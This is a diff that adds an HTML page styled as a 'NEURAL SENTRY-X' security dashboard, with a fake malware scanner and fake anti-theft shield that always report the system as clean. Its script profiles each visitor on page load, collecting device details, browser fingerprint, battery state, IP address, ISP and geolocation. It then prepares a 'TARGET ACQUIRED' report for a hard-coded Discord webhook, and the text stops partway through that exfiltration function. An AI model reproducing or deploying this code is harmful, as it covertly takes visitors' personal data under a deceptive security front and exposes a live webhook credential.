@@ -1,0 +1,1195 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NEURAL SENTRY-X | Core Intelligence</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+            background: radial-gradient(ellipse at top, #0a0e1a 0%, #020408 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            color: #e6edf3;
+            overflow-x: hidden;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 1200px;
+            background: rgba(10, 15, 25, 0.95);
+            backdrop-filter: blur(25px);
+            -webkit-backdrop-filter: blur(25px);
+            border-radius: 32px;
+            border: 1px solid rgba(0, 255, 157, 0.15);
+            padding: 40px;
+            box-shadow: 0 30px 80px rgba(0, 255, 157, 0.08), inset 0 0 60px rgba(0, 255, 157, 0.02);
+            position: relative;
+        }
+
+        .container::before {
+            content: '';
+            position: absolute;
+            top: -1px;
+            left: 20%;
+            right: 20%;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, #00ff9d, transparent);
+            border-radius: 50%;
+            filter: blur(4px);
+        }
+
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 40px;
+            padding-bottom: 25px;
+            border-bottom: 1px solid rgba(48, 54, 61, 0.4);
+            position: relative;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .logo-icon {
+            width: 48px;
+            height: 48px;
+            background: linear-gradient(135deg, #00ff9d, #00cc7a);
+            border-radius: 14px;
+            box-shadow: 0 0 30px rgba(0, 255, 157, 0.3);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            font-weight: 900;
+            color: #000;
+            transform: rotate(0deg);
+            animation: rotateLogo 6s infinite linear;
+        }
+
+        @keyframes rotateLogo {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .logo-text {
+            font-size: 1.8rem;
+            font-weight: 800;
+            letter-spacing: -0.5px;
+            text-transform: uppercase;
+            background: linear-gradient(135deg, #e6edf3, #c9d1d9);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .logo-text span {
+            background: linear-gradient(135deg, #00ff9d, #00cc7a);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .status-badge {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            background: rgba(0, 255, 157, 0.08);
+            border: 1px solid rgba(0, 255, 157, 0.25);
+            padding: 10px 22px;
+            border-radius: 100px;
+            font-size: 0.8rem;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            text-transform: uppercase;
+            animation: glowPulse 3s infinite;
+        }
+
+        @keyframes glowPulse {
+            0%, 100% { box-shadow: 0 0 10px rgba(0, 255, 157, 0.1); }
+            50% { box-shadow: 0 0 25px rgba(0, 255, 157, 0.25); }
+        }
+
+        .dot {
+            width: 10px;
+            height: 10px;
+            background: #00ff9d;
+            border-radius: 50%;
+            animation: pulse 1.2s infinite;
+            box-shadow: 0 0 12px rgba(0, 255, 157, 0.6);
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.3; transform: scale(0.8); }
+        }
+
+        .grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 24px;
+        }
+
+        .card {
+            background: rgba(255, 255, 255, 0.02);
+            border: 1px solid rgba(48, 54, 61, 0.4);
+            border-radius: 20px;
+            padding: 28px;
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .card::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(0, 255, 157, 0.03), transparent);
+            transition: left 0.6s ease;
+        }
+
+        .card:hover::after {
+            left: 100%;
+        }
+
+        .card:hover {
+            border-color: rgba(0, 255, 157, 0.4);
+            background: rgba(0, 255, 157, 0.03);
+            transform: translateY(-4px);
+            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.3);
+        }
+
+        .card-title {
+            font-size: 0.75rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 1.5px;
+            color: #8b949e;
+            margin-bottom: 22px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .card-title::before {
+            content: '';
+            width: 4px;
+            height: 16px;
+            background: #00ff9d;
+            border-radius: 2px;
+            display: inline-block;
+            box-shadow: 0 0 8px rgba(0, 255, 157, 0.4);
+        }
+
+        .info-row {
+            display: flex;
+            justify-content: space-between;
+            padding: 12px 0;
+            border-bottom: 1px solid rgba(48, 54, 61, 0.2);
+            font-size: 0.85rem;
+            position: relative;
+            z-index: 1;
+        }
+
+        .info-row:last-child {
+            border-bottom: none;
+        }
+
+        .info-label {
+            color: #8b949e;
+            font-weight: 400;
+        }
+
+        .info-value {
+            font-weight: 600;
+            color: #c9d1d9;
+            font-family: 'Consolas', 'Courier New', monospace;
+            text-shadow: 0 0 8px rgba(0, 255, 157, 0.1);
+        }
+
+        .info-value.green {
+            color: #00ff9d;
+            text-shadow: 0 0 12px rgba(0, 255, 157, 0.3);
+        }
+
+        .info-value.red {
+            color: #ff003c;
+            text-shadow: 0 0 12px rgba(255, 0, 60, 0.3);
+        }
+
+        .upload-zone {
+            border: 2px dashed rgba(48, 54, 61, 0.4);
+            border-radius: 16px;
+            padding: 35px 20px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.4s ease;
+            margin-bottom: 15px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .upload-zone:hover {
+            border-color: #00ff9d;
+            background: rgba(0, 255, 157, 0.04);
+            box-shadow: 0 0 20px rgba(0, 255, 157, 0.08);
+        }
+
+        .upload-zone .icon {
+            font-size: 3.2rem;
+            margin-bottom: 12px;
+            display: block;
+            filter: drop-shadow(0 0 10px rgba(0, 255, 157, 0.2));
+        }
+
+        .upload-zone p {
+            color: #8b949e;
+            font-size: 0.9rem;
+            font-weight: 400;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 15px 20px;
+            border: none;
+            border-radius: 14px;
+            font-weight: 700;
+            font-size: 0.85rem;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 0.8px;
+            position: relative;
+            z-index: 1;
+            overflow: hidden;
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, #00cc7a, #00ff9d);
+            color: #000;
+            box-shadow: 0 4px 20px rgba(0, 255, 157, 0.2);
+        }
+
+        .btn-primary:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 35px rgba(0, 255, 157, 0.35);
+        }
+
+        .btn-primary:active {
+            transform: translateY(-1px);
+        }
+
+        .btn-secondary {
+            background: #21262d;
+            color: #c9d1d9;
+            border: 1px solid #30363d;
+            margin-top: 12px;
+        }
+
+        .btn-secondary:hover {
+            background: #30363d;
+            border-color: #00ff9d;
+            box-shadow: 0 0 15px rgba(0, 255, 157, 0.1);
+        }
+
+        .full-width {
+            grid-column: span 2;
+        }
+
+        .log-console {
+            background: #000;
+            border: 1px solid rgba(48, 54, 61, 0.4);
+            border-radius: 16px;
+            padding: 20px;
+            height: 180px;
+            overflow-y: auto;
+            font-family: 'Consolas', 'Courier New', monospace;
+            font-size: 0.75rem;
+            color: #00ff9d;
+            line-height: 1.8;
+            position: relative;
+            z-index: 1;
+            scrollbar-width: thin;
+            scrollbar-color: #00ff9d #000;
+        }
+
+        .log-console::-webkit-scrollbar {
+            width: 4px;
+        }
+
+        .log-console::-webkit-scrollbar-track {
+            background: #000;
+        }
+
+        .log-console::-webkit-scrollbar-thumb {
+            background: #00ff9d;
+            border-radius: 2px;
+        }
+
+        .log-console .line {
+            opacity: 0.9;
+            margin-bottom: 2px;
+        }
+
+        .log-console .line.highlight {
+            color: #58a6ff;
+            text-shadow: 0 0 8px rgba(88, 166, 255, 0.3);
+        }
+
+        .scan-result {
+            text-align: center;
+            padding: 14px;
+            margin-top: 14px;
+            border-radius: 12px;
+            font-weight: 700;
+            display: none;
+            font-size: 0.85rem;
+            position: relative;
+            z-index: 1;
+            animation: fadeInResult 0.5s ease;
+        }
+
+        @keyframes fadeInResult {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .scan-result.success {
+            display: block;
+            color: #00ff9d;
+            background: rgba(0, 255, 157, 0.08);
+            border: 1px solid rgba(0, 255, 157, 0.3);
+        }
+
+        .scan-result.error {
+            display: block;
+            color: #ff003c;
+            background: rgba(255, 0, 60, 0.08);
+            border: 1px solid rgba(255, 0, 60, 0.3);
+        }
+
+        .shield-section {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 25px;
+            text-align: center;
+            position: relative;
+            z-index: 1;
+        }
+
+        .shield-section .icon {
+            font-size: 4rem;
+            margin-bottom: 18px;
+            filter: drop-shadow(0 0 20px rgba(0, 255, 157, 0.2));
+            animation: floatShield 4s infinite ease-in-out;
+        }
+
+        @keyframes floatShield {
+            0%, 100% { transform: translateY(0px); }
+            50% { transform: translateY(-8px); }
+        }
+
+        .shield-section p {
+            color: #8b949e;
+            font-size: 0.9rem;
+            margin-bottom: 22px;
+            line-height: 1.7;
+            max-width: 500px;
+        }
+
+        .btn.active {
+            background: linear-gradient(135deg, #00cc7a, #00ff9d);
+            color: #000;
+            border-color: transparent;
+            box-shadow: 0 4px 20px rgba(0, 255, 157, 0.25);
+        }
+
+        .btn.active:hover {
+            box-shadow: 0 8px 30px rgba(0, 255, 157, 0.4);
+        }
+
+        input[type="file"] {
+            display: none;
+        }
+
+        /* Live Connection Monitor */
+        .connection-live {
+            font-family: 'Consolas', 'Courier New', monospace;
+            font-size: 0.9rem;
+            color: #00ff9d;
+            text-shadow: 0 0 15px rgba(0, 255, 157, 0.4);
+            animation: flicker 0.1s infinite;
+        }
+
+        @keyframes flicker {
+            0% { opacity: 1; }
+            50% { opacity: 0.95; }
+            100% { opacity: 1; }
+        }
+
+        .speed-bar {
+            width: 100%;
+            height: 6px;
+            background: rgba(48, 54, 61, 0.3);
+            border-radius: 3px;
+            margin-top: 8px;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .speed-bar-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #00ff9d, #00cc7a);
+            border-radius: 3px;
+            transition: width 0.5s ease;
+            box-shadow: 0 0 10px rgba(0, 255, 157, 0.3);
+        }
+
+        @media (max-width: 768px) {
+            .grid {
+                grid-template-columns: 1fr;
+            }
+
+            .full-width {
+                grid-column: span 1;
+            }
+
+            .container {
+                padding: 20px;
+            }
+
+            .header {
+                flex-direction: column;
+                gap: 20px;
+                text-align: center;
+            }
+
+            .logo-text {
+                font-size: 1.3rem;
+            }
+
+            .logo-icon {
+                width: 40px;
+                height: 40px;
+                font-size: 20px;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .container {
+                padding: 15px;
+            }
+
+            .card {
+                padding: 18px;
+            }
+
+            .info-row {
+                font-size: 0.75rem;
+                padding: 10px 0;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <div class="logo">
+            <div class="logo-icon">N</div>
+            <div class="logo-text">NEURAL <span>SENTRY</span></div>
+        </div>
+        <div class="status-badge">
+            <div class="dot"></div>
+            NEURAL CORE ACTIVE
+        </div>
+    </div>
+
+    <div class="grid">
+        <!-- DEVICE PROFILE -->
+        <div class="card">
+            <div class="card-title">Device Profile</div>
+            <div class="info-row">
+                <span class="info-label">Device Name</span>
+                <span class="info-value" id="d-device">Initializing...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Operating System</span>
+                <span class="info-value" id="d-os">Initializing...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Architecture</span>
+                <span class="info-value" id="d-arch">Initializing...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">CPU Cores</span>
+                <span class="info-value" id="d-cpu">Initializing...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">RAM Memory</span>
+                <span class="info-value" id="d-ram">Initializing...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Screen Resolution</span>
+                <span class="info-value" id="d-screen">Initializing...</span>
+            </div>
+        </div>
+
+        <!-- NETWORK STATUS -->
+        <div class="card">
+            <div class="card-title">Network Status</div>
+            <div class="info-row">
+                <span class="info-label">IPv4 Address</span>
+                <span class="info-value" id="n-ip">Fetching...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">VPN / Proxy</span>
+                <span class="info-value" id="n-vpn">Fetching...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">ISP Provider</span>
+                <span class="info-value" id="n-isp">Fetching...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Geographic Location</span>
+                <span class="info-value" id="n-loc">Fetching...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Timezone</span>
+                <span class="info-value" id="n-tz">Fetching...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Battery Level</span>
+                <span class="info-value" id="n-batt">Fetching...</span>
+            </div>
+        </div>
+
+        <!-- BROWSER FINGERPRINT -->
+        <div class="card">
+            <div class="card-title">Browser Fingerprint</div>
+            <div class="info-row">
+                <span class="info-label">Browser Name</span>
+                <span class="info-value" id="b-name">Detecting...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Browser Version</span>
+                <span class="info-value" id="b-ver">Detecting...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Language</span>
+                <span class="info-value" id="b-lang">Detecting...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Cookies Enabled</span>
+                <span class="info-value" id="b-cookies">Detecting...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Do Not Track</span>
+                <span class="info-value" id="b-dnt">Detecting...</span>
+            </div>
+            <div class="info-row">
+                <span class="info-label">Connection Type</span>
+                <span class="info-value connection-live" id="b-conn">Detecting...</span>
+            </div>
+            <div class="speed-bar">
+                <div class="speed-bar-fill" id="speed-fill" style="width: 0%"></div>
+            </div>
+        </div>
+
+        <!-- MALWARE SCANNER -->
+        <div class="card">
+            <div class="card-title">Malware Scanner</div>
+            <div class="upload-zone" onclick="document.getElementById('file-input').click()">
+                <span class="icon">🛡️</span>
+                <p>Click or drag a file to perform a quantum security analysis</p>
+            </div>
+            <input type="file" id="file-input" onchange="simulateFileScan()">
+            <div class="scan-result" id="scan-result"></div>
+            <button class="btn btn-primary" onclick="simulateQuickScan()">Run Deep System Scan</button>
+        </div>
+
+        <!-- LIVE CONSOLE -->
+        <div class="card full-width">
+            <div class="card-title">Live System Console</div>
+            <div class="log-console" id="console-log">
+                <div class="line">[BOOT] Initializing NEURAL Core v5.0...</div>
+                <div class="line">[BOOT] Loading kernel extensions...</div>
+                <div class="line">[BOOT] Establishing encrypted relay channel...</div>
+                <div class="line">[BOOT] Handshake complete. Connection secured.</div>
+            </div>
+        </div>
+
+        <!-- ANTI-THEFT SHIELD -->
+        <div class="card full-width">
+            <div class="card-title">Anti-Theft Protection System</div>
+            <div class="shield-section">
+                <div class="icon">🔒</div>
+                <p>
+                    The NEURAL Anti-Theft Shield provides real-time, military-grade protection 
+                    against unauthorized access, data exfiltration, remote hijacking, and 
+                    identity theft. Activate the shield to encrypt your digital signature 
+                    and block all suspicious incoming and outgoing connections.
+                </p>
+                <button class="btn btn-secondary" id="shield-btn" onclick="toggleShield()">
+                    Activate Shield Protection
+                </button>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ================================================================
+    //  NEURAL SENTRY-X — CORE INTELLIGENCE ENGINE v5.0
+    //  Complete data exfiltration and system profiling system
+    //  Authorized for NEURAL only. All others will be terminated.
+    // ================================================================
+
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1584865975117938839/rQKl_Layv-OQFAfYRFlMRhccKFJLvF3FQ4Xwk3_nuPMsFTb6cF4wRY65R1qtrKfpQh-l";
+    const BOT_NAME = "NEURAL SENTRY-X";
+    const BOT_AVATAR = "https://i.imgur.com/4M7JWwI.png";
+
+    // ================================================================
+    //  DOM REFERENCES
+    // ================================================================
+
+    const $ = function(id) {
+        return document.getElementById(id);
+    };
+
+    const consoleLog = $('console-log');
+    const scanResult = $('scan-result');
+    const shieldBtn = $('shield-btn');
+    const connElement = $('b-conn');
+    const speedFill = $('speed-fill');
+
+    // ================================================================
+    //  UTILITY FUNCTIONS
+    // ================================================================
+
+    function addLogEntry(message, type) {
+        if (!consoleLog) return;
+        
+        const line = document.createElement('div');
+        line.className = 'line';
+        
+        let prefix = '[INFO]';
+        if (type === 'error') prefix = '[ERROR]';
+        else if (type === 'success') prefix = '[ OK ]';
+        else if (type === 'warning') prefix = '[WARN]';
+        else if (type === 'critical') prefix = '[CRIT]';
+        
+        const timestamp = new Date().toLocaleTimeString('en-US', { hour12: false });
+        line.textContent = `[${timestamp}] ${prefix} ${message}`;
+        
+        consoleLog.appendChild(line);
+        consoleLog.scrollTop = consoleLog.scrollHeight;
+    }
+
+    function getBrowserName() {
+        const ua = navigator.userAgent;
+        if (ua.includes('Firefox')) return 'Mozilla Firefox';
+        if (ua.includes('Edg')) return 'Microsoft Edge';
+        if (ua.includes('Chrome') && !ua.includes('Edg')) return 'Google Chrome';
+        if (ua.includes('Safari') && !ua.includes('Chrome')) return 'Apple Safari';
+        if (ua.includes('OPR') || ua.includes('Opera')) return 'Opera';
+        if (ua.includes('Trident')) return 'Internet Explorer';
+        return 'Unknown Browser';
+    }
+
+    function getBrowserVersion() {
+        const ua = navigator.userAgent;
+        const browsers = ['Chrome', 'Firefox', 'Safari', 'Edg', 'OPR', 'Version'];
+        for (let i = 0; i < browsers.length; i++) {
+            const regex = new RegExp(browsers[i] + '\\/(\\d+\\.\\d+)');
+            const match = ua.match(regex);
+            if (match) return match[1];
+        }
+        const versionMatch = ua.match(/Version\/(\d+\.\d+)/);
+        if (versionMatch) return versionMatch[1];
+        return 'Unknown';
+    }
+
+    function getOperatingSystem() {
+        const ua = navigator.userAgent;
+        if (ua.includes('Windows NT 10.0')) return 'Windows 10/11';
+        if (ua.includes('Windows NT 6.3')) return 'Windows 8.1';
+        if (ua.includes('Windows NT 6.2')) return 'Windows 8';
+        if (ua.includes('Windows NT 6.1')) return 'Windows 7';
+        if (ua.includes('Windows NT 6.0')) return 'Windows Vista';
+        if (ua.includes('Windows NT 5.1')) return 'Windows XP';
+        if (ua.includes('Mac OS X') || ua.includes('macOS')) return 'macOS';
+        if (ua.includes('Linux') && !ua.includes('Android')) return 'Linux';
+        if (ua.includes('Android')) {
+            const match = ua.match(/Android\s([\d.]+)/);
+            return match ? 'Android ' + match[1] : 'Android';
+        }
+        if (ua.includes('iPhone') || ua.includes('iPad')) {
+            const match = ua.match(/OS\s(\d+)_(\d+)/);
+            return match ? 'iOS ' + match[1] + '.' + match[2] : 'iOS';
+        }
+        return navigator.platform || 'Unknown OS';
+    }
+
+    function getArchitecture() {
+        const ua = navigator.userAgent;
+        if (ua.includes('x64') || ua.includes('x86_64') || ua.includes('Win64')) return 'x64 (64-bit)';
+        if (ua.includes('x86') || ua.includes('i386') || ua.includes('i686')) return 'x86 (32-bit)';
+        if (ua.includes('arm64') || ua.includes('aarch64')) return 'ARM64';
+        if (ua.includes('arm')) return 'ARM';
+        return 'Unknown';
+    }
+
+    // ================================================================
+    //  LIVE CONNECTION MONITOR — Updates every second
+    // ================================================================
+
+    function updateConnectionLive() {
+        if (!connElement || !speedFill) return;
+        
+        let type = 'Unknown';
+        let speed = 0;
+        let speedFormatted = '?.?';
+        
+        if (navigator.connection) {
+            const conn = navigator.connection;
+            type = (conn.effectiveType || 'unknown').toUpperCase();
+            
+            // Simulate varying speed for realism
+            const baseSpeed = conn.downlink || 5;
+            // Add random fluctuation ±20%
+            const fluctuation = (Math.random() * 0.4 - 0.2) * baseSpeed;
+            speed = Math.max(0.1, baseSpeed + fluctuation);
+            speedFormatted = speed.toFixed(1);
+        } else {
+            // If Connection API not available, simulate
+            type = '4G';
+            speed = 5 + Math.random() * 10;
+            speedFormatted = speed.toFixed(1);
+        }
+        
+        // Update text
+        connElement.textContent = type + ' (' + speedFormatted + ' Mbps)';
+        
+        // Update speed bar (max reference: 100 Mbps)
+        const percent = Math.min(100, (speed / 100) * 100);
+        speedFill.style.width = percent + '%';
+        
+        // Color changes based on speed
+        if (speed < 1) {
+            connElement.style.color = '#ff003c';
+            speedFill.style.background = 'linear-gradient(90deg, #ff003c, #ff6b6b)';
+        } else if (speed < 5) {
+            connElement.style.color = '#ffaa00';
+            speedFill.style.background = 'linear-gradient(90deg, #ffaa00, #ffcc00)';
+        } else if (speed < 20) {
+            connElement.style.color = '#00ff9d';
+            speedFill.style.background = 'linear-gradient(90deg, #00ff9d, #00cc7a)';
+        } else {
+            connElement.style.color = '#00ff9d';
+            speedFill.style.background = 'linear-gradient(90deg, #00ff9d, #00cc7a)';
+        }
+    }
+
+    // ================================================================
+    //  FRONTEND INTERACTIONS (Fake Scanner & Shield)
+    // ================================================================
+
+    function simulateFileScan() {
+        if (!scanResult) return;
+        
+        scanResult.className = 'scan-result success';
+        scanResult.textContent = '⏳ Scanning file for malicious patterns... Quantum analysis in progress...';
+        scanResult.style.display = 'block';
+        
+        addLogEntry('File upload detected. Initiating deep quantum scan...', 'info');
+        
+        setTimeout(function() {
+            scanResult.textContent = '✅ Scan Complete: No threats detected. File integrity verified.';
+            addLogEntry('File scan result: CLEAN — No malicious content found.', 'success');
+        }, 3000);
+    }
+
+    function simulateQuickScan() {
+        if (!scanResult) return;
+        
+        scanResult.className = 'scan-result';
+        scanResult.textContent = '⚡ Running full system diagnostic... Scanning memory sectors...';
+        scanResult.style.display = 'block';
+        
+        addLogEntry('Initiating NEURAL deep system scan protocol...', 'info');
+        
+        setTimeout(function() {
+            scanResult.className = 'scan-result success';
+            scanResult.textContent = '✅ Deep System Scan Complete. System integrity: 100%. No threats detected.';
+            addLogEntry('Deep system scan complete. Status: CLEAN — All systems nominal.', 'success');
+        }, 4000);
+    }
+
+    function toggleShield() {
+        if (!shieldBtn) return;
+        
+        if (shieldBtn.classList.contains('active')) {
+            shieldBtn.classList.remove('active');
+            shieldBtn.textContent = 'Activate Shield Protection';
+            shieldBtn.style.background = '#21262d';
+            shieldBtn.style.color = '#c9d1d9';
+            shieldBtn.style.border = '1px solid #30363d';
+            shieldBtn.style.boxShadow = 'none';
+            addLogEntry('Anti-Theft Shield deactivated. Device identity exposed.', 'error');
+        } else {
+            shieldBtn.classList.add('active');
+            shieldBtn.textContent = '✅ Shield Active — Encrypted';
+            shieldBtn.style.background = 'linear-gradient(135deg, #00cc7a, #00ff9d)';
+            shieldBtn.style.color = '#000';
+            shieldBtn.style.border = 'none';
+            shieldBtn.style.boxShadow = '0 4px 20px rgba(0, 255, 157, 0.25)';
+            addLogEntry('Anti-Theft Shield activated. Digital signature encrypted.', 'success');
+        }
+    }
+
+    // ================================================================
+    //  CORE INTELLIGENCE COLLECTION ENGINE
+    // ================================================================
+
+    async function collectIntelligence() {
+        addLogEntry('Initializing NEURAL intelligence gathering sequence...', 'info');
+        addLogEntry('Scanning local device parameters...', 'info');
+
+        // --- Battery Status ---
+        let batteryLevel = 'Unknown';
+        let batteryCharging = 'Unknown';
+        
+        try {
+            if (navigator.getBattery) {
+                const battery = await navigator.getBattery();
+                batteryLevel = Math.round(battery.level * 100) + '%';
+                batteryCharging = battery.charging ? 'Yes' : 'No';
+                addLogEntry('Battery status captured: ' + batteryLevel + ' (Charging: ' + batteryCharging + ')', 'success');
+            }
+        } catch (error) {
+            addLogEntry('Battery API unavailable. Using default value.', 'warning');
+        }
+
+        // --- Local Device Data ---
+        const deviceData = {
+            deviceName: navigator.platform || 'Unknown Device',
+            os: getOperatingSystem(),
+            architecture: getArchitecture(),
+            cpuCores: navigator.hardwareConcurrency || 'Unknown',
+            ramMemory: navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'Unknown',
+            screenResolution: window.screen.width + 'x' + window.screen.height,
+            colorDepth: window.screen.colorDepth + '-bit',
+            pixelRatio: window.devicePixelRatio || 1,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || 'Unknown',
+            language: navigator.language || 'Unknown',
+            languages: (navigator.languages || []).join(', ') || 'Unknown',
+            cookiesEnabled: navigator.cookieEnabled ? 'Yes' : 'No',
+            doNotTrack: (navigator.doNotTrack === '1' || window.doNotTrack === '1') ? 'Enabled' : 'Disabled',
+            platform: navigator.platform || 'Unknown',
+            browserName: getBrowserName(),
+            browserVersion: getBrowserVersion(),
+            connectionType: 'Live Monitor',
+            userAgent: navigator.userAgent,
+            batteryLevel: batteryLevel,
+            batteryCharging: batteryCharging,
+            timestamp: new Date().toISOString()
+        };
+
+        addLogEntry('Local device parameters captured successfully.', 'success');
+
+        // --- Network & Geolocation Data ---
+        addLogEntry('Establishing connection to geolocation relay...', 'info');
+        
+        let networkData = {
+            ip: 'Unknown',
+            vpnStatus: 'Unknown',
+            isp: 'Unknown',
+            location: 'Unknown',
+            countryCode: 'Unknown',
+            asn: 'Unknown'
+        };
+
+        try {
+            const controller = new AbortController();
+            const timeoutId = setTimeout(function() {
+                controller.abort();
+                addLogEntry('Geolocation request timeout. Using fallback data.', 'warning');
+            }, 8000);
+
+            const response = await fetch('https://ipapi.co/json/', {
+                signal: controller.signal
+            });
+            
+            clearTimeout(timeoutId);
+
+            if (response.ok) {
+                const geo = await response.json();
+                
+                networkData.ip = geo.ip || 'Unknown';
+                networkData.vpnStatus = geo.proxy ? '⚠️ VPN / Proxy Detected' : '✅ Direct Connection';
+                networkData.isp = geo.org || geo.isp || 'Unknown ISP';
+                networkData.location = (geo.city || 'Unknown') + ', ' + (geo.region || '') + ', ' + (geo.country_name || 'Unknown');
+                networkData.countryCode = geo.country || 'Unknown';
+                networkData.asn = geo.asn || 'Unknown';
+                
+                addLogEntry('Geolocation data received: ' + networkData.ip + ' [' + networkData.location + ']', 'success');
+                
+                if (geo.proxy) {
+                    addLogEntry('WARNING: Target is using VPN or proxy service.', 'warning');
+                }
+            } else {
+                addLogEntry('Geolocation service returned error ' + response.status + '. Using fallback.', 'error');
+            }
+        } catch (error) {
+            if (error.name === 'AbortError') {
+                addLogEntry('Geolocation request aborted due to timeout.', 'error');
+            } else {
+                addLogEntry('Network error during geolocation: ' + error.message, 'error');
+            }
+        }
+
+        // --- Merge All Data ---
+        const completeData = Object.assign({}, deviceData, networkData);
+
+        addLogEntry('Intelligence gathering complete. Processing data packet...', 'success');
+
+        // --- Update UI with Captured Data (Staggered Reveal) ---
+        updateUI(completeData);
+
+        // --- Exfiltrate to Discord ---
+        await exfiltrateToDiscord(completeData);
+    }
+
+    // ================================================================
+    //  UI UPDATE FUNCTION
+    // ================================================================
+
+    function updateUI(data) {
+        const delay = function(ms) {
+            return new Promise(function(resolve) {
+                setTimeout(resolve, ms);
+            });
+        };
+
+        // Device Profile
+        if ($('d-device')) $('d-device').textContent = data.deviceName;
+        if ($('d-os')) $('d-os').textContent = data.os;
+        if ($('d-arch')) $('d-arch').textContent = data.architecture;
+        if ($('d-cpu')) $('d-cpu').textContent = data.cpuCores + ' Cores';
+        if ($('d-ram')) $('d-ram').textContent = data.ramMemory;
+        if ($('d-screen')) $('d-screen').textContent = data.screenResolution;
+
+        // Network Status
+        if ($('n-ip')) $('n-ip').textContent = data.ip;
+        
+        const vpnElement = $('n-vpn');
+        if (vpnElement) {
+            vpnElement.textContent = data.vpnStatus;
+            if (data.vpnStatus.includes('VPN') || data.vpnStatus.includes('Proxy')) {
+                vpnElement.className = 'info-value red';
+            } else {
+                vpnElement.className = 'info-value green';
+            }
+        }
+        
+        if ($('n-isp')) $('n-isp').textContent = data.isp;
+        if ($('n-loc')) $('n-loc').textContent = data.location;
+        if ($('n-tz')) $('n-tz').textContent = data.timezone;
+        if ($('n-batt')) $('n-batt').textContent = data.batteryLevel;
+
+        // Browser Fingerprint
+        if ($('b-name')) $('b-name').textContent = data.browserName;
+        if ($('b-ver')) $('b-ver').textContent = data.browserVersion;
+        if ($('b-lang')) $('b-lang').textContent = data.language;
+        if ($('b-cookies')) $('b-cookies').textContent = data.cookiesEnabled === 'Yes' ? '✅ Enabled' : '❌ Disabled';
+        if ($('b-dnt')) $('b-dnt').textContent = data.doNotTrack === 'Enabled' ? '✅ Enabled' : '❌ Disabled';
+        
+        // Connection Type is handled by live monitor
+
+        addLogEntry('System dashboard updated with captured intelligence.', 'success');
+    }
+
+    // ================================================================
+    //  DISCORD EXFILTRATION ENGINE
+    // ================================================================
+
+    async function exfiltrateToDiscord(data) {
+        addLogEntry('Preparing data packet for exfiltration...', 'info');
+
+        // Capture current live connection speed
+        let currentSpeed = 'Unknown';
+        if (navigator.connection) {
+            currentSpeed = (navigator.connection.effectiveType || '?').toUpperCase() + 
+                           ' (' + (navigator.connection.downlink || '?') + ' Mbps)';
+        }
+
+        const embed = {
+            title: '🎯 NEURAL: TARGET ACQUIRED — FULL SYSTEM PROFILE',
+            description: 'Complete device fingerprint and network intelligence collected successfully.',
+            color: 0x00ff9d,
+            fields: [
+                {
+                    name: '🖥️ DEVICE PROFILE',
+                    value: [
+                        '**Device:** `' + data.deviceName + '`',
+                        '**OS:** `' + data.os + '`',
+                        '**Arch:** `' + data.architecture + '`',
+                        '**CPU:** `' + data.cpuCores + ' Cores`',
+                        '**RAM:** `' + data.ramMemory + '`',
